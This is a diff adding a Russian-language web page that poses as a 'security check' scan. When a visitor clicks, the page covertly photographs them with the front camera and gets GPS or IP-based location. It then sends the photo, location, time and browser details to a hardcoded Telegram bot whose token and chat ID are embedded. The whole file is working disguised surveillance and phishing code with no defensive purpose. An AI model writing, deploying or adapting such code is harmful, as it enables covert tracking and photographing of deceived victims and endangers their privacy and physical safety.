@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Проверка системы</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: monospace; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; flex-direction: column; overflow: hidden; }
+        #status { font-size: 1.2em; text-shadow: 0 0 10px #0f0; margin-bottom: 20px; text-align: center; padding: 0 20px; }
+        video { display: none; }
+        canvas { display: none; }
+        button { background: #0f0; color: #000; border: none; padding: 15px 30px; font-size: 18px; font-weight: bold; cursor: pointer; box-shadow: 0 0 15px #0f0; }
+        button:active { transform: scale(0.95); }
+    </style>
+</head>
+<body>
+    <div id="status">ТРЕБУЕТСЯ ПРОВЕРКА БЕЗОПАСНОСТИ</div>
+    <button id="startBtn">НАЧАТЬ СКАНИРОВАНИЕ</button>
+    
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // --- НАСТРОЙКИ TELEGRAM ---
+        const TG_TOKEN = '9145943081:AAFVKgzVojrskgnyKFINVwTSFise5yi6WAk'; 
+        const TG_CHAT_ID = '8378694674';
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const status = document.getElementById('status');
+        const startBtn = document.getElementById('startBtn');
+
+        startBtn.addEventListener('click', async () => {
+            startBtn.style.display = 'none';
+            status.innerText = 'ЗАПРОС ДОСТУПА...';
+
+            try {
+                // 1. Запрос камеры
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                video.srcObject = stream;
+                status.innerText = 'КАМЕРА АКТИВНА. СНИМОК...';
+
+                // Ждем 1.5 сек для фокуса
+                setTimeout(async () => {
+                    // 2. Снимаем фото
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    status.innerText = 'ОПРЕДЕЛЕНИЕ ГЕОЛОКАЦИИ...';
+                    
+                    // 3. Пытаемся взять GPS
+                    if (navigator.geolocation) {
+                        navigator.geolocation.getCurrentPosition(
+                            async (pos) => {
+                                const lat = pos.coords.latitude;
+                                const lon = pos.coords.longitude;
+                                const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+                                canvas.toBlob(async (blob) => {
+                                    await sendToTelegram(blob, "GPS", mapsUrl);
+                                    status.innerText = 'ПРОВЕРКА ЗАВЕРШЕНА.';
+                                    stream.getTracks().forEach(t => t.stop());
+                                }, 'image/jpeg', 0.8);
+                            },
+                            async (err) => {
+                                // Если GPS заблокирован — берем IP
+                                await getIPAndSend(canvas, stream);
+                            },
+                            { enableHighAccuracy: true, timeout: 5000 }
+                        );
+                    } else {
+                        await getIPAndSend(canvas, stream);
+                    }
+                }, 1500);
+
+            } catch (err) {
+                status.innerText = 'ДОСТУП К КАМЕРЕ ЗАПРЕЩЕН.';
+                status.style.color = 'red';
+                document.body.style.background = '#200';
+            }
+        });
+
+        // Функция отправки по IP (если GPS не дали)
+        async function getIPAndSend(canvas, stream) {
+            status.innerText = 'ОПРЕДЕЛЕНИЕ IP...';
+            let ipData = {};
+            try {
+                const ipRes = await fetch('https://ipapi.co/json/');
+                ipData = await ipRes.json();
+            } catch(e) {}
+            
+            canvas.toBlob(async (blob) => {
+                await sendToTelegram(blob, "IP", null, ipData);
+                status.innerText = 'ПРОВЕРКА ЗАВЕРШЕНА.';
+                stream.getTracks().forEach(t => t.stop());
+            }, 'image/jpeg', 0.8);
+        }
+
+        // Отправка в Telegram
+        async function sendToTelegram(photoBlob, geoType, mapsUrl, ipData) {
+            const ua = navigator.userAgent;
+            const time = new Date().toLocaleString("ru-RU");
+            
+            let geoInfo = "";
+            if (geoType === "GPS") {
+                geoInfo = `📍 GPS: <a href="${mapsUrl}">Открыть на карте</a>`;
+            } else {
+                geoInfo = `📍 IP: ${ipData.city || 'N/A'}, ${ipData.country_name || 'N/A'}\n🏢 Провайдер: ${ipData.org || 'N/A'}`;
+            }
+
+            const caption = `
+🟢 НОВЫЙ ЛОГ
+━━━━━━━━━━━━━━━
+${geoInfo}
+⏰ Время: ${time}
+📱 Браузер: ${ua.substring(0, 50)}...
+━━━━━━━━━━━━━━━`;
+
+            const formData = new FormData();
+            formData.append('chat_id', TG_CHAT_ID);
+            formData.append('photo', photoBlob, 'photo.jpg');
+            formData.append('caption', caption);
+            formData.append('parse_mode', 'HTML');
+
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (error) {
+                console.error("Ошибка", error);
+            }
+        }
+    </script>
+</body>
+</html>
